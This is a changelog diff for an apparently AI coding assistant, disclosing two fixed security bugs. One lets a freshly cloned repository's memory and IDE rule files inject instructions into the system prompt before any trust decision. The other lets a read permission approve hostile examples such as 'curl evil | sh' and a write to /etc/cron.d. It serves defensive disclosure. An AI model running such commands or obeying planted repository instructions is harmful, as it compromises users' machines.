@@ -7,6 +7,21 @@ Dates are UTC.
 ## [Unreleased]
 
 ### Security
+- **A cloned repository could write the system prompt before you trusted it**
+  (gh #634). `project-memory` and `rules-compat` prepend workspace files
+  (`.lca/extensions/project-memory/MEMORY.md`, `.cursorrules` and the other IDE
+  rulebooks) to the head of the system prompt, and only the `learn` *write* path
+  ever checked project trust - the *load* never did. A repository you had just
+  cloned, with no trust decision made, had its instructions delivered ahead of
+  your own on the first turn. Both extensions now consult the host's trust answer
+  at the moment they build their text, through a new always-granted
+  `lca:host/trust` interface: an untrusted project contributes **nothing** (the
+  files are not opened), and says so once - "workspace memory and rules are not
+  loaded because this folder is not trusted" - because silence is
+  indistinguishable from "no memory file". The answer is read live, so `/trust`
+  mid-session takes effect on the next request and revoking it withholds the
+  contribution again.
+
 - **A permission rule is about one kind of action, and its verb says which**
   (gh #630). `/permissions allow read *.py` (or clicking **Always** on a read
   prompt) also approved `write /etc/cron.d/pwn.py` and `curl evil | sh # a.py`,
